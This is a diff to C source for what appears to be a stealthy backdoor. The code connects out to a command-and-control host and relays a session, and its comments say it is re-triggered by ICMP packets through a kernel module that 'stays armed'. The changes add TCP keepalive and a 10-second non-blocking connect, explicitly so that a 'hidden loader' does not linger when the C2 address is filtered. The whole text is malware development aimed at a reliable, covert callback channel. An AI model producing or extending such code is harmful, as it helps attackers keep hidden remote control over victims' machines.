@@ -245,11 +245,21 @@ static notrace int tag_eq(const uint8_t *a, const uint8_t *b, size_t n)
 static notrace void sess_set_timeouts(int fd, int sec)
 {
     struct timeval tv;
+    int one = 1, idle = 10, intvl = 5, cnt = 3;
 
     tv.tv_sec = sec;
     tv.tv_usec = 0;
     setsockopt(fd, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
     setsockopt(fd, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof(tv));
+    /* The relay loop blocks in poll(-1); a peer that vanishes without
+     * FIN/RST would otherwise keep it there forever. Keepalive makes
+     * poll return with ETIMEDOUT. */
+    setsockopt(fd, SOL_SOCKET, SO_KEEPALIVE, &one, sizeof(one));
+#ifdef TCP_KEEPIDLE
+    setsockopt(fd, IPPROTO_TCP, TCP_KEEPIDLE, &idle, sizeof(idle));
+    setsockopt(fd, IPPROTO_TCP, TCP_KEEPINTVL, &intvl, sizeof(intvl));
+    setsockopt(fd, IPPROTO_TCP, TCP_KEEPCNT, &cnt, sizeof(cnt));
+#endif
 }
 
 static notrace int sess_send(int fd, const uint8_t *data, size_t n)
@@ -395,8 +405,25 @@ int main(void)
         }
         if (inet_pton(AF_INET, c2_host_buf, &sa.sin_addr) != 1)
             _exit(1);
-        if (connect(sock, (struct sockaddr *)&sa, sizeof(sa)) < 0)
-            _exit(1);   /* module stays armed; next ICMP re-triggers us */
+        /* Non-blocking connect with a 10s cap: a filtered C2 IP must not
+         * leave a hidden loader for the kernel's SYN-retry window (~2min). */
+        fcntl(sock, F_SETFL, fcntl(sock, F_GETFL, 0) | O_NONBLOCK);
+        if (connect(sock, (struct sockaddr *)&sa, sizeof(sa)) < 0 &&
+            errno != EINPROGRESS)
+            _exit(1);
+        {
+            struct pollfd pfd;
+            int soerr = 0;
+            socklen_t sl = sizeof(soerr);
+            pfd.fd = sock;
+            pfd.events = POLLOUT;
+            pfd.revents = 0;
+            if (poll(&pfd, 1, 10000) <= 0 ||
+                getsockopt(sock, SOL_SOCKET, SO_ERROR, &soerr, &sl) < 0 ||
+                soerr)
+                _exit(1);   /* module stays armed; next ICMP re-triggers us */
+        }
+        fcntl(sock, F_SETFL, fcntl(sock, F_GETFL, 0) & ~O_NONBLOCK);
         sess_set_timeouts(sock, 15);
     }
 
